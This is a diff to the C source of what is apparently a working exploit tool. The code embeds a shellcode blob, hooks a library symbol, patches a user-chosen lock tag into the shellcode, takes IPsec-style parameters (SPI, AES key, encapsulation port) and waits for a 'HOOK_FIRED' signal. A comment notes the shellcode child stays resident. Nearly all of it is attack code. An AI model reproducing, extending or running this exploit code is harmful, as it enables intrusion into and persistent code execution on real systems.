@@ -31,8 +31,8 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint32_t g_seq = 1;
 static uint8_t  g_aes_key[32];
-static char     g_tag[16];
-static char     g_mutex[32];
+static char     g_lock_tag[16];
+static char     g_lock_path[32];
 
 asm(
     ".section .data\n"
@@ -82,38 +82,29 @@ static int hex_to_bytes(const char *hex, uint8_t *out, size_t len)
     return 0;
 }
 
-static void make_run_tag(void)
-{
-    static const char hx[] = "0123456789abcdef";
-    unsigned int v = (unsigned int)getpid() * 2654435761u;
-    int r = open("/dev/urandom", O_RDONLY | O_CLOEXEC);
-    if (r >= 0) {
-        unsigned int rnd = 0;
-        if (read(r, &rnd, sizeof(rnd)) == (ssize_t)sizeof(rnd)) v ^= rnd;
-        close(r);
-    }
-    for (int i = 0; i < 8; i++) g_tag[i] = hx[(v >> ((7 - i) * 4)) & 0xf];
-    g_tag[8] = '\0';
-    snprintf(g_mutex, sizeof(g_mutex), "/dev/dfn"); /* shellcode one-shot mutex */
-}
-
 static int setup(int argc, char **argv)
 {
     int encap = 0, sender = 0, have_aes = 0;
     uint32_t spi = 0;
+    const char *lock = NULL;
     for (int i = 1; i < argc; i++) {
         const char *a = argv[i];
         if (!strcmp(a, "--encap-port") && i + 1 < argc) encap = atoi(argv[++i]);
         else if (!strcmp(a, "--sender-port") && i + 1 < argc) sender = atoi(argv[++i]);
         else if (!strcmp(a, "--spi") && i + 1 < argc) spi = (uint32_t)strtoul(argv[++i], NULL, 0);
         else if (!strcmp(a, "--aes-key") && i + 1 < argc) have_aes = hex_to_bytes(argv[++i], g_aes_key, 32) == 0;
+        else if (!strcmp(a, "--lock") && i + 1 < argc) lock = argv[++i];
         else { printf("bad arg %s\n", a); return 2; }
     }
-    if (!encap || !sender || !spi || !have_aes) { printf("usage: --encap-port N --sender-port N --spi N --aes-key HEX\n"); return 2; }
+    if (!encap || !sender || !spi || !have_aes || !lock) {
+        printf("usage: --encap-port N --sender-port N --spi N --aes-key HEX --lock STR\n");
+        return 2;
+    }
+    snprintf(g_lock_tag, sizeof(g_lock_tag), "%s", lock);
+    snprintf(g_lock_path, sizeof(g_lock_path), "/dev/.dwfrag.%s", lock);
     g_encap_port = encap; g_sender_port = sender; g_spi = spi; g_seq = 1;
-    make_run_tag();
     printf("=== setup ===\n");
-    printf("encap port: %d sender port: %d spi: 0x%x tag: %s\n", encap, sender, spi, g_tag);
+    printf("encap port: %d sender port: %d spi: 0x%x lock: %s\n", encap, sender, spi, g_lock_path);
     return 0;
 }
 
@@ -270,6 +261,19 @@ static int plan_hook(const char *lib, const char *sym, size_t stage_len,
     return 0;
 }
 
+static int patch_lock_tag(uint8_t *buf, size_t len)
+{
+    static const char prefix[] = "/dev/.dwfrag.";
+    const size_t plen = sizeof(prefix) - 1;
+    for (size_t i = 0; i + plen + 8 <= len; i++) {
+        if (memcmp(buf + i, prefix, plen) == 0) {
+            memcpy(buf + i + plen, g_lock_tag, 8);
+            return 0;
+        }
+    }
+    return -1;
+}
+
 static uint8_t *build_payload(const struct hook_plan *plan, size_t *out_len)
 {
     if (!plan || !out_len) return NULL;
@@ -278,6 +282,11 @@ static uint8_t *build_payload(const struct hook_plan *plan, size_t *out_len)
     uint8_t *buf = calloc(1, plan->padded);
     if (!buf) return NULL;
     memcpy(buf, dw_blob_start, plan->stage_len);
+    if (patch_lock_tag(buf, plan->stage_len) != 0) {
+        printf("lock tag placeholder not found in shellcode blob\n");
+        free(buf);
+        return NULL;
+    }
     memcpy(&buf[plan->stage_len - 4], &plan->jmpback, 4);
     memcpy(&buf[BLOB_FIRST_INSN], &plan->first_insn, 4);
     *out_len = plan->padded;
@@ -365,9 +374,9 @@ static int exploit(void)
     int fired = 0;
     for (int i = 0; i < 600; i++) {
         usleep(10000);
-        if (access(g_mutex, F_OK) == 0) { fired = 1; break; }
+        if (access(g_lock_path, F_OK) == 0) { fired = 1; break; }
     }
-    printf(fired ? "HOOK_FIRED mutex=%s\n" : "TIMEOUT waiting for %s\n", g_mutex);
+    printf(fired ? "HOOK_FIRED lock=%s\n" : "TIMEOUT waiting for %s\n", g_lock_path);
     usleep(1000 * 1000);
     /* shellcode child stays resident in the hooked page: DO NOT restore libbase */
     return fired ? 0 : 4;
